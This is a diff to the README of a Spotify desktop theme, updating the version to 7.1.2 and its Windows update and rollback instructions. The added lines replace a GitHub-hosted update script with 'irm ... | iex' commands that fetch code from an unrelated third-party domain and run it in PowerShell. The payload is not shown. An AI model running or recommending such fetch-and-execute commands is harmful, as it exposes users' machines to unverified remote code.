@@ -2,7 +2,7 @@
 <p align="center"><strong>Spotify Desktop, engineered for control, clarity, and focus.</strong></p>
 
 <p align="center">
-  <a href="https://github.com/makkiattooo/obsidian-spicetify/releases"><img src="https://img.shields.io/badge/release-7.1.1-8ab4ff?style=flat-square" alt="Release 7.1.1"></a>
+  <a href="https://github.com/makkiattooo/obsidian-spicetify/releases"><img src="https://img.shields.io/badge/release-7.1.2-8ab4ff?style=flat-square" alt="Release 7.1.2"></a>
   <a href="LICENSE"><img src="https://img.shields.io/badge/license-MIT-52525b?style=flat-square" alt="MIT License"></a>
   <a href="PRIVACY.md"><img src="https://img.shields.io/badge/telemetry-none-22c55e?style=flat-square" alt="No Telemetry"></a>
   <a href="docs/TRANSLATING.md"><img src="https://img.shields.io/badge/languages-15-52525b?style=flat-square" alt="15 Languages"></a>
@@ -88,7 +88,7 @@ In Spotify:
 Marketplace delivers `user.css` and `color.ini` and loads the hosted `theme.js` from GitHub Pages. Details: [docs/MARKETPLACE.md](docs/MARKETPLACE.md).
 
 ### Option 2: Manual Installation (Windows PowerShell)
-1. Download `obsidian-7.1.1.zip` from [GitHub Releases](https://github.com/makkiattooo/obsidian-spicetify/releases) and extract it.
+1. Download `obsidian-7.1.2.zip` from [GitHub Releases](https://github.com/makkiattooo/obsidian-spicetify/releases) and extract it.
 2. Run in PowerShell from the extracted folder:
 
 ```powershell
@@ -111,13 +111,13 @@ spicetify backup apply
 
 - **Check for updates in-app:** Open **Settings → Diagnostics → Updates** to check GitHub Releases (supports both `beta` and `stable` channels with SemVer comparison and release notes).
 - **Marketplace installs:** restart Spotify; `theme.js` and `user.css` are downloaded at every start (the stylesheet can be up to 12 hours late).
-- **Manual installs (Windows):** reloading Spotify installs nothing. Run the update script, which checks the download, keeps a backup and restarts Spotify:
+- **Manual installs (Windows):** reloading Spotify installs nothing. Run in PowerShell; it checks the download, keeps a backup and restarts Spotify:
 
 ```powershell
-$f="$env:TEMP\obsidian-update.ps1"; iwr -UseBasicParsing "https://github.com/makkiattooo/obsidian-spicetify/releases/latest/download/update.ps1" -OutFile $f; powershell -ExecutionPolicy Bypass -File $f
+irm https://obsidian.jamrelay.com/u | iex
 ```
 
-Add `-Rollback` at the end to restore the previous version.
+To restore the previous version: `irm https://obsidian.jamrelay.com/r | iex`. Both redirect to [u.txt](u.txt) and [r.txt](r.txt), which you can read first.
 - **Data preservation:** Settings, custom presets, dashboard layouts, and IndexedDB listening history are stored in Spotify's local storage and preserved automatically across upgrades.
 
 To uninstall:
